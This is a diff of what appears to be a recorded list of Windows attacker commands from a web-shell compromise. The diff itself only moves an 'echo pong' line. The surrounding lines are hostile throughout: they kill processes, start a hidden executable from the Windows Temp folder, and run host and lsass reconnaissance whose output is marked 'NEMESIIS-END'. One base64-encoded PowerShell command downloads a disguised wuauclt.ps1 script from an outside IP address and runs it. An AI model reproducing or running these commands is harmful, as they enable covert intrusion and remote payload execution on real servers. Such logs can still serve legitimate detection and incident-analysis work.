@@ -41,6 +41,7 @@ taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&
 (whoami) > %TEMP%\nf3d1cf 2> %TEMP%\mf3d1cf & echo NEMESIIS-END>>%TEMP%\nf3d1cf
 %TEMP%\w.cmd
 cd /d "%TEMP%" & %SystemRoot%\System32\wbem\wmic.exe process where "name='cmd.exe'" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul
+echo pong
 powershell -nop -w hidden -c "Start-Process -FilePath 'C:\Windows\Temp\SyncHost.exe' -WindowStyle Hidden"
 whoami
 cd /d "%TEMP%" & %SystemRoot%\System32\wbem\wmic.exe process where "name='cmd.exe'" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1
@@ -163,7 +164,6 @@ type C:\Windows\Temp\p.txt 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 (whoami /user & whoami /groups & hostname & ver & time /t & reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v BuildLabEx & reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v InstallDate & tasklist | findstr /i "w3wp lsass") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (wmic process list brief) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 dir C:\Users\Public\ado\Temp2
-echo pong
 powershell -nop -w hidden -enc CgAkAGQAPQAnAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABNAGkAYwByAG8AcwBvAGYAdAAuAE4ARQBUAFwARgByAGEAbQBlAHcAbwByAGsANgA0AFwAdgA0AC4AMAAuADMAMAAzADEAOQBcAFQAZQBtAHAAbwByAGEAcgB5ACAAQQBTAFAALgBOAEUAVAAgAEYAaQBsAGUAcwAnAAoAJABzAD0AKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADIALgAyADcALgAxADIALgA4ADYAOgA4ADAAOQAwAC8AZgBpAGwAZQAvAHcAdQBhAHUAYwBsAHQALgBwAHMAMQAnACkACgBpAGYAKAAkAHMAKQB7AAoAIAAgAFsASQBPAC4ARgBpAGwAZQBdADoAOgBXAHIAaQB0AGUAQQBsAGwAVABlAHgAdAAoACgASgBvAGkAbgAtAFAAYQB0AGgAIAAkAGQAIAAnAHcAdQBhAHUAYwBsAHQALgBwAHMAMQAnACkALAAgACQAcwApAAoAIAAgAEcAZQB0AC0AQwBpAG0ASQBuAHMAdABhAG4AYwBlACAAVwBpAG4AMwAyAF8AUAByAG8AYwBlAHMAcwAgAC0ARgBpAGwAdABlAHIAIAAiAE4AYQBtAGUAPQAnAHAAbwB3AGUAcgBzAGgAZQBsAGwALgBlAHgAZQAnACIAIAB8ACAAVwBoAGUAcgBlAC0ATwBiAGoAZQBjAHQAIAB7ACAAJABfAC4AQwBvAG0AbQBhAG4AZABMAGkAbgBlACAALQBsAGkAawBlACAAJwAqAHcAdQBhAHUAYwBsAHQALgBwAHMAMQAqACcAIAB9ACAAfAAgAEYAbwByAEUAYQBjAGgALQBPAGIAagBlAGMAdAAgAHsAIAB0AHIAeQB7ACAAUwB0AG8AcAAtAFAAcgBvAGMAZQBzAHMAIAAtAEkAZAAgACQAXwAuAFAAcgBvAGMAZQBzAHMASQBkACAALQBGAG8AcgBjAGUAIAB9AGMAYQB0AGMAaAB7AH0AIAB9AAoAIAAgAFMAdABhAHIAdAAtAFMAbABlAGUAcAAgAC0ATQBpAGwAbABpAHMAZQBjAG8AbgBkAHMAIAA1ADAAMAAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAAcABvAHcAZQByAHMAaABlAGwAbAAgAC0AVwBvAHIAawBpAG4AZwBEAGkAcgBlAGMAdABvAHIAeQAgACQAZAAgAC0A
 tasklist /fi "IMAGENAME eq dt_mcb.exe" /fo csv & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 whoami 2>&1
